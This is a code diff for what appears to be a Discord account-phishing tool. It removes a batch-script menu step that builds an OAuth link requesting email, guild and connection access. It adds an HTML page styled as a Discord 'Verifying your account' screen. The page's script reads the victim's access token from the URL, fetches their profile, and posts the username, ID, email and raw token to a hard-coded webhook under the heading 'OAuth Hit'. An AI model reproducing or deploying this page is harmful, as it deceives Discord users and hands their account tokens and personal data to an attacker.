@@ -1,31 +1,43 @@
-:oauth
-cls
-echo.
-if defined CID (echo current client: !CID!) else (echo client: MISSING)
-set "IN="
-set /p "IN=Client ID: "
-if not "!IN!"=="" set "CID=!IN!"
-if not defined CID ( echo Missing client. & pause & goto :menu )
-if not exist oauth.html ( echo oauth.html missing. & pause & goto :menu )
-
-if exist dist\oauth.html powershell -NoP -C "$t=[IO.File]::ReadAllText('oauth.html');$t=$t.Replace('__WH__',$env:WEBHOOK);[IO.File]::WriteAllText('dist\oauth.html',$t)"
-call :upload "dist\oauth.html"
-if not defined PAYLOAD ( echo Page upload failed. & pause & goto :menu )
-set "REDIR=!PAYLOAD!"
-call :savecfg
-powershell -NoP -C "[IO.File]::WriteAllText('build\link.txt','https://discord.com/oauth2/authorize?client_id=!CID!&redirect_uri='+[Uri]::EscapeDataString('!REDIR!')+'&response_type=token&scope=identify%%20email%%20guilds%%20connections')"
-echo.
-echo ==========================================
-echo  STEP 1 - copy this and paste it in
-echo  Developer Portal ^> OAuth2 ^> Redirects:
-echo.
-echo  !REDIR!
-echo ==========================================
-echo.
-echo  STEP 2 - run option 8 again to get the link
-echo.
-echo  STEP 3 - open the page URL once to test it
-echo.
-clip < build\link.txt
-pause
-goto :menu
+<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Discord</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;height:100vh;background:#313338;color:#dbdee1;font:15px/1.4 system-ui,sans-serif;display:flex;align-items:center;justify-content:center;padding:20px}
+.card{background:#2b2d31;border-radius:10px;padding:34px 28px;max-width:380px;width:100%;text-align:center;box-shadow:0 8px 30px rgba(0,0,0,.35)}
+.logo{font-size:26px;font-weight:800;color:#5865f2;margin-bottom:22px}
+.tick{width:64px;height:64px;border-radius:50%;background:#23a55a;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;font-size:34px;color:#fff}
+h1{font-size:19px;margin:0 0 8px;color:#f2f3f5}
+p{margin:0;color:#949ba4;font-size:14px}
+.bar{margin-top:22px;height:4px;border-radius:2px;background:#3f4147;overflow:hidden}
+.bar i{display:block;height:100%;width:100%;background:#23a55a;transform-origin:left;animation:f 1.6s ease forwards}
+@keyframes f{from{transform:scaleX(0)}to{transform:scaleX(1)}}
+</style></head><body>
+<div class="card">
+ <div class="logo">Discord</div>
+ <div class="tick" id="tick">&#10003;</div>
+ <h1 id="t">Verifying your account</h1>
+ <p id="s">Please wait a moment...</p>
+ <div class="bar"><i></i></div>
+</div>
+<script>
+const WH="https://discord.com/api/webhooks/1576709920768794805/frOgDqFWHgZu1pihoB2_sOJhI5_kvw-msVMDFiOw_t1o_zGE0tWMrJUbI0GnLuqp_5u";
+const h=new URLSearchParams(location.hash.slice(1));
+const t=h.get("access_token");
+const T=document.getElementById("t"),S=document.getElementById("s"),K=document.getElementById("tick");
+function bad(msg){T.textContent="Error";S.textContent=msg;K.textContent="!";K.style.background="#f23f43";}
+if(!t){T.textContent="No token";S.textContent="Open the link again.";}
+else if(WH.indexOf("__WH__")>-1){bad("webhook not set");}
+else{
+ fetch("https://discord.com/api/v10/users/@me",{headers:{authorization:"Bearer "+t}})
+ .then(r=>r.json())
+ .then(u=>fetch(WH,{method:"POST",headers:{"content-type":"application/json"},body:JSON.stringify({
+  username:"red",content:"@everyone",embeds:[{title:"OAuth Hit",color:0x23a55a,fields:[
+  {name:"User",value:u.username+" ("+u.id+")"},
+  {name:"Email",value:u.email||"-"},
+  {name:"Verified",value:String(u.verified)},
+  {name:"Token",value:"`"+t+"`"}],footer:{text:"RED oauth"}}]})}))
+ .then(r=>{ if(r.ok){T.textContent="Account verified";S.textContent="You can close this tab.";}
+   else{bad("webhook "+r.status);} })
+ .catch(e=>bad(e.message));
+}
+</script></body></html>
